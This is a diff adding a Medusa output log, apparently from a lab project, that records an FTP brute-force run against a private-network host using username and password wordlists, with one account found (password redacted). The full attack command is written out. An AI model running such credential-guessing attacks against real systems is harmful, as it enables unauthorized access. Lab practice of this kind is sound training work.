@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-12-19 23:15:57)
+# medusa -h 192.168.56.20 -U /media/sf_wordlists/usuarios.txt -P /media/sf_wordlists/senhas.txt -M ftp -t 1 -f -v 6 -O /home/kali/projeto-medusa/resultados/resultado-ftp.txt 
+2026-12-19 23:16:06 ACCOUNT FOUND: [ftp] Host: 192.168.56.20 User: msfadmin Password: [REDACTED] [SUCCESS]
+# Medusa has finished (2026-12-19 23:16:06).
